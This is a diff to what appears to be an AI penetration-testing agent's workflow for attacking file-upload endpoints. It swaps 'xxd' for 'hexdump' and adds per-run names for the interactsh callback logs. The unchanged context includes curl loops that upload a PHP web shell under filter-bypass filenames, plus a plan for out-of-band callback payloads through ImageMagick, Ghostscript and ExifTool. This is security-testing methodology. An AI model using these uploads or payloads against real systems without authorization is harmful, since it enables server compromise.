@@ -39,7 +39,7 @@ This workflow uses only tools already present in the agent runtime. No new Kali 
 
 - `query_graph` to inventory upload endpoints, MIME hints, parameters, and known technologies from prior recon
 - `execute_curl` for crafted multipart bodies, presigned PUT/POST flows, header rotation, and follow-up GETs against the served file
-- `kali_shell` for one-off CLI tasks: `xxd` for magic-byte inspection, `zip` for archive crafting, `printf` for binary header injection, `interactsh-client` for OOB callbacks, `jq` for JSON inspection, `dig` for DNS callback verification
+- `kali_shell` for one-off CLI tasks: `hexdump -C` for magic-byte inspection, `zip` for archive crafting, `printf` for binary header injection, `interactsh-client` for OOB callbacks, `jq` for JSON inspection, `dig` for DNS callback verification
 - `execute_code` (Python) for byte-level payload crafting (magic-byte spoofing, polyglot construction, OOXML / ODT repackaging, EXIF / XMP injection, zip-slip and symlink-in-zip generation, EICAR variants, presigned URL signing tests) and for orchestrating multi-step upload-then-fetch loops
 - `execute_playwright` to capture authenticated cookies / CSRF tokens from real upload UIs when the API path is opaque, and to confirm browser-side behaviour (inline render vs. attachment) on the served URL
 - `execute_nuclei` for opportunistic checks against published upload-handler templates after a candidate endpoint is identified
@@ -113,10 +113,10 @@ The goal of Phase 1 is to map every upload boundary the application exposes, cla
    ```
    Note which fields the client controls (`Content-Type`, `Content-Disposition`, `acl`, `x-amz-meta-*`, `key`) and which are signed by the server. Anything client-controllable that the server later trusts is a Phase 2 target.
 
-6. **Stand up an OOB collector** (used in Phase 2 for blind toolchain hits and async processor probing):
+6. **Stand up an OOB collector** (used in Phase 2 for blind toolchain hits and async processor probing): Replace `RUN` with a short random token you pick once for this workflow (for example the output of `openssl rand -hex 4`) and reuse it in every file name: all your chats share your sandbox's `/tmp`, so a fixed name would read another chat's callbacks as this one's.
    ```bash
-   interactsh-client -v -o /tmp/upload-oast.log &
-   sleep 3 && grep -E "https?://[a-z0-9.-]+oast\." /tmp/upload-oast.log | tail -1
+   interactsh-client -v -o /tmp/upload-oast-RUN.log &
+   sleep 3 && grep -E "https?://[a-z0-9.-]+oast\." /tmp/upload-oast-RUN.log | tail -1
    ```
    Save the issued domain. Phase 2 will inject it into ImageMagick MVG payloads, Ghostscript `%pipe%` chains, ExifTool URL fields, and OOXML hyperlinks.
 
@@ -167,7 +167,7 @@ done
 ```bash
 # Unicode dot, trailing dot, trailing space, null-byte (legacy stacks)
 for name in 'shell.php%00.png' 'shell.php.' 'shell.php ' 'shell.php\u200d' 'shell.php\x00.jpg' 'shell..php' 'shell%2ephp'; do
-  printf '%s' "$name" | xxd
+  printf '%s' "$name" | hexdump -C
   curl -sk -X POST "https://<target>/api/upload" \
     -H "Authorization: Bearer $TOKEN" \
     -F "file=@/tmp/shell.php;filename=$name;type=image/png"
@@ -204,7 +204,7 @@ Send each polyglot through the upload flow with the extension and `Content-Type`
 ```bash
 # Validate magic bytes survived the pipeline
 curl -sk "https://<served-url>" -o /tmp/served.bin
-xxd /tmp/served.bin | head -3
+hexdump -C /tmp/served.bin | head -3
 ```
 
 #### 2.4 Config drops (Apache, PHP-FPM, IIS, .NET)
